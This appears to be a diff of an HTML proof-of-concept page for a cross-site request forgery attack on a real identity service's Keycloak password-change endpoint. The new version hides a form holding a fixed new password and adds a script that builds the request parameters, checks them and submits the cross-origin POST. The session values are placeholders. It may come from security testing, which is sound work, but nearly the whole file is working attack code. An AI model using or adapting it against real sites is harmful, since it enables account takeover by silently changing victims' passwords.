@@ -3,70 +3,104 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Epik Password Change CSRF Test</title>
-<style>
-    body {
-        background: #111827;
-        color: #f9fafb;
-        font-family: Arial, sans-serif;
-        padding: 30px;
-    }
-    .container {
-        max-width: 700px;
-        margin: auto;
-        background: #1f2937;
-        padding: 25px;
-        border-radius: 10px;
-    }
-    button {
-        background: #2563eb;
-        color: white;
-        padding: 12px 22px;
-        border: 0;
-        border-radius: 6px;
-        cursor: pointer;
-    }
-    pre {
-        white-space: pre-wrap;
-        overflow-wrap: anywhere;
-    }
-</style>
+    <title>Epik CSRF Test</title>
 </head>
 <body>
-<div class="container">
-<h2>Epik UPDATE_PASSWORD</h2>
-<p>Keycloak POST Request Structure Test</p>
-<form
-    method="POST"
-    enctype="application/x-www-form-urlencoded"
-    action="https://id.epik.com/auth/realms/epik/login-actions/required-action">
-    <!-- Query Parameters -->
-    <input type="hidden"
-           name="session_code"
-           value="FRESH_TEST_SESSION_CODE">
-    <input type="hidden"
-           name="execution"
-           value="UPDATE_PASSWORD">
-    <input type="hidden"
-           name="client_id"
-           value="account-console">
-    <input type="hidden"
-           name="tab_id"
-           value="FRESH_TEST_TAB_ID">
-    <input type="hidden"
-           name="client_data"
-           value="FRESH_TEST_CLIENT_DATA">
-    <!-- POST Body -->
-    <input type="hidden"
-           name="password-new"
-           value="QWERT12345#qw">
-    <input type="hidden"
-           name="password-confirm"
-           value="QWERT12345#qw">
-    <button type="submit">
-        Submit Test Request
-    </button>
+
+<h2>Epik UPDATE_PASSWORD POST Request Test</h2>
+
+<button id="run">Run PoC</button>
+<pre id="status">Ready</pre>
+
+<form id="csrfForm"
+      method="POST"
+      enctype="application/x-www-form-urlencoded"
+      style="display:none;">
+
+    <input type="hidden" name="password-new" value="QWERT12345#qs">
+    <input type="hidden" name="password-confirm" value="QWERT12345#qs">
+
 </form>
-</div>
+
+<script>
+"use strict";
+
+const TARGET =
+"https://id.epik.com/auth/realms/epik/login-actions/required-action";
+
+const PARAMETERS = [
+    ["session_code", "FRESH_SESSION_CODE"],
+    ["execution", "UPDATE_PASSWORD"],
+    ["client_id", "account-console"],
+    ["tab_id", "FRESH_TAB_ID"],
+    ["client_data", "FRESH_CLIENT_DATA"]
+];
+
+const PASSWORD = "QWERT12345#qs";
+
+document.getElementById("run").addEventListener("click", function () {
+
+    const params = new URLSearchParams();
+
+    for (const [key, value] of PARAMETERS) {
+        params.append(key, value);
+    }
+
+    const requestURL = TARGET + "?" + params.toString();
+
+    // Validate all 5 query parameters
+    const generated = new URL(requestURL);
+
+    const missing = PARAMETERS.filter(([key, value]) =>
+        generated.searchParams.get(key) !== value
+    );
+
+    if (missing.length > 0 ||
+        generated.searchParams.size !== 5) {
+
+        document.getElementById("status").textContent =
+            "Query validation failed: " + JSON.stringify(missing);
+
+        return;
+    }
+
+    // Validate POST body parameters
+    const form = document.getElementById("csrfForm");
+
+    const body = new FormData(form);
+
+    const expected = [
+        ["password-new", PASSWORD],
+        ["password-confirm", PASSWORD]
+    ];
+
+    const invalidBody = expected.filter(([key, value]) =>
+        body.get(key) !== value
+    );
+
+    if (invalidBody.length > 0 || body.entries().next().done) {
+
+        document.getElementById("status").textContent =
+            "POST body validation failed.";
+
+        return;
+    }
+
+    document.getElementById("status").textContent =
+        "All 5 query parameters validated.\n" +
+        "Both POST body parameters validated.\n\n" +
+        "Target: " + requestURL +
+        "\n\nSubmitting POST request...";
+
+    console.log("POST Target:", requestURL);
+    console.log("POST Body:", [...body.entries()]);
+
+    // Submit the cross-origin POST request
+    form.action = requestURL;
+    form.submit();
+
+});
+</script>
+
 </body>
 </html>
